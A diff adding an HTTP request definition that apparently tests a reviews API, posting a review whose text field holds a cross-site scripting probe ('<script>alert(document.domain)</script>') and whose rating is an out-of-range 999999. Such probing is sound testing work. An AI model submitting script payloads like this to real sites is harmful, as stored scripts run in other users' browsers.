@@ -1,0 +1,15 @@
+$kind: http-request
+url: "{{base}}/api/reviews"
+method: POST
+headers:
+  Authorization: Bearer {{token_}}
+  Content-Type: application/json
+body:
+  type: json
+  content: |-
+    {
+      "reviewContent": "<script>alert(document.domain)</script>",
+      "rating": 999999,
+      "reviewDate": "2020-01-01"
+    }
+order: 1000
